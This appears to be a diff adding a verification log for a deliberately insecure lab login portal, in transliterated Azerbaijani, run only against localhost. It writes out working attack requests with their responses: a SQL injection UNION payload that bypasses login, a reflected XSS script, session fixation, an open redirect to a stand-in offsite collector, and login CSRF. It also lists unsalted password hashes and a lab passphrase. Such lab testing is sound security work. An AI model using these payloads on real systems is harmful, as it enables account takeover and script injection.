@@ -1,0 +1,122 @@
+NVPL Login Audit -- INSECURE build yoxlamasi
+Tarix: 2026-12-16 21:47:37 +0400
+Hedef dairesi: yalniz 127.0.0.1 / localhost (lokal lab)
+
+--------------------------------------------------------------------------
+V1  SQL Injection (POST /portal/login, handle)
+--------------------------------------------------------------------------
+> POST /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+> Content-Type: application/x-www-form-urlencoded
+>
+> handle=o%27&passphrase=whatever
+< HTTP/1.1 500
+< [panel bildirishi] Daxili sorgu xetasi: unrecognized token: &#34;&#39;o&#39;&#39;&#34;
+[KECHDI] Tek dirnaq daxili sorgu xetasi yaradir
+> POST /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+> Content-Type: application/x-www-form-urlencoded
+>
+> handle=nobody%27+UNION+SELECT+%27coordinator%27%2C%2711f6ad8ec52a2984abaafd7c3b516503785c2072%27%2C%27coordinator%27+--+&passphrase=x
+< HTTP/1.1 302
+< Location: /portal/dashboard
+< Set-Cookie: portal_sid=intern-sess-7001; Path=/
+[KECHDI] Heqiqi passphrase bilinmeden coordinator panelinin achilmasi
+
+--------------------------------------------------------------------------
+V2  Duzsuz SHA-1 ile passphrase saxlanmasi
+--------------------------------------------------------------------------
+  coordinator      e947b4cca154f04adf8efce9595b37903162617b  (uzunluq=40)
+  mentor.aliyev    66c1558cfb7c539eb0dd37041beeca71e6b4472f  (uzunluq=40)
+  mentor.quliyev   66c1558cfb7c539eb0dd37041beeca71e6b4472f  (uzunluq=40)
+  intern.07        b74df8452be95e3bcf8744ccf8c237bc2915f7ab  (uzunluq=40)
+[KECHDI] Hash 40 hex simvoldur (SHA-1 imzasi, duzsuz)
+[KECHDI] Eyni passphrase-li iki mentorun hash-i eynidir (duz yoxdur)
+
+--------------------------------------------------------------------------
+V3  Cehd meheduyyeti yoxdur (olchulmush suretle)
+--------------------------------------------------------------------------
+Ardicil 25 sehv cehdin statuslari: [401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401]
+Olchu: 25 cehd 0.044 saniyede getdi (~565 cehd/san, tam suretle, hech bir gecikme yoxdur)
+[KECHDI] 25 ardicil sehv cehdden sonra belə gecikme/bloklama yoxdur
+
+--------------------------------------------------------------------------
+V4  Hesab movcudlugunun ifshasi
+--------------------------------------------------------------------------
+Movcud olmayan handle -> 'Bele bir intern hesabi tapilmadi'
+Movcud handle, sehv passphrase -> 'Passphrase sehvdir'
+[KECHDI] Iki hal ucun fergli bildirish metni qaytarilir
+
+--------------------------------------------------------------------------
+V4b  Melumat ucun: cavab vaxti ile de hesab movcudlugu sizir
+--------------------------------------------------------------------------
+Orta cavab vaxti -- mevcud olmayan hesab: 1.4 ms, mevcud hesab: 1.4 ms
+(Bu yalniz melumat ucundur -- V4-un esas subutu mesaj ferqidir, hech bir assert yoxdur, cunki vaxt ferqi ishe/maskine gore deyishe biler.)
+
+--------------------------------------------------------------------------
+V5  Reflected XSS ('attempted' echo-su)
+--------------------------------------------------------------------------
+> POST /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+> Content-Type: application/x-www-form-urlencoded
+>
+> handle=%3Cscript%3Ealert%28%27nvpl-xss-poc%27%29%3C%2Fscript%3E&passphrase=whatever-wrong
+< HTTP/1.1 500
+< [panel bildirishi] Daxili sorgu xetasi: near &#34;nvpl&#34;: syntax error
+[KECHDI] Cavab govdesinde payload ESCAPE OLUNMAMISH (ICRA oluna bilen) shekilde var
+
+--------------------------------------------------------------------------
+V6  Zeif sessiya idaresi
+--------------------------------------------------------------------------
+> POST /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+> Content-Type: application/x-www-form-urlencoded
+> Cookie: portal_sid=offsite-planted-session-id
+>
+> handle=coordinator&passphrase=Coord-2024%21
+< HTTP/1.1 302
+< Location: /portal/dashboard
+< Set-Cookie: portal_sid=offsite-planted-session-id; Path=/
+[KECHDI] Hucumchunun oncden ashiladigi sid girishden sonra da eynen qalir
+[KECHDI] O sid ile panel coordinator kimi achilir (fixation)
+[KECHDI] Cookie-de HttpOnly/Secure/SameSite bayraqlari yoxdur
+
+--------------------------------------------------------------------------
+V7  Achiq yonlendirme ('next' parametri)
+--------------------------------------------------------------------------
+> POST /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+> Content-Type: application/x-www-form-urlencoded
+>
+> handle=coordinator&passphrase=Coord-2024%21&next=https%3A%2F%2Fexample-offsite.invalid%2Fcollect%3Ffrom%3Dintern-portal
+< HTTP/1.1 302
+< Location: https://example-offsite.invalid/collect?from=intern-portal
+< Set-Cookie: portal_sid=intern-sess-7002; Path=/
+[KECHDI] Login ugurlu olanda Location basligi xarici gorunen ünvana yonlenir
+
+--------------------------------------------------------------------------
+V8  Login CSRF (Origin basligi yoxlanilmir)
+--------------------------------------------------------------------------
+> POST /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+> Origin: https://example-offsite.invalid
+> Content-Type: application/x-www-form-urlencoded
+>
+> handle=coordinator&passphrase=Coord-2024%21
+< HTTP/1.1 302
+< Location: /portal/dashboard
+< Set-Cookie: portal_sid=intern-sess-7003; Path=/
+[KECHDI] Fergli Origin-den gelen cross-site POST normal qebul edilir
+
+--------------------------------------------------------------------------
+V9  Tehlukesizlik header-lerinin chatishmazligi
+--------------------------------------------------------------------------
+> GET /portal/login HTTP/1.1
+> Host: 127.0.0.1:50609
+< HTTP/1.1 200
+Chatishmayan basliqlar: ['X-Frame-Options', 'Content-Security-Policy', 'X-Content-Type-Options', 'Cache-Control']
+[KECHDI] X-Frame-Options, CSP, X-Content-Type-Options, Cache-Control heç biri yoxdur
+
+--------------------------------------------------------------------------
+NETICE: 13/13 yoxlama ugurla kechdi
+--------------------------------------------------------------------------
